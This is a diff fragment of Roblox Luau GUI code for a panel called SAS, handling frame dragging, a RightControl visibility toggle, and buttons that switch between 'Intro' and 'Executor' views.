+	UIS.InputChanged:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+			if dragToggle then
+				updateInput(input)
+			end
+		end
+	end)
+end;
+task.spawn(C_2d);
+-- StarterGui.SAS.Main.LocalScript
+local function C_30()
+	local script = G2L["30"]
+
+	local UIS = game:GetService("UserInputService")
+
+	local intr = script.Parent.intr
+	local intro = script.Parent.Intro
+	local exec = script.Parent.exec
+	local executor = script.Parent.Executor
+
+	local open = true
+
+	UIS.InputBegan:Connect(function(input, gp)
+		if gp then return end
+
+		if input.KeyCode == Enum.KeyCode.RightControl then
+			open = not open
+			script.Parent.Visible = open
+		end
+	end)
+
+	intr.MouseButton1Click:Connect(function()
+		intro.Visible = true
+		executor.Visible = false
+	end)
+
+	exec.MouseButton1Click:Connect(function()
+		intro.Visible = false
+		executor.Visible = true
+	end)
+end
+task.spawn(C_30);
+
+return G2L["1"], require;
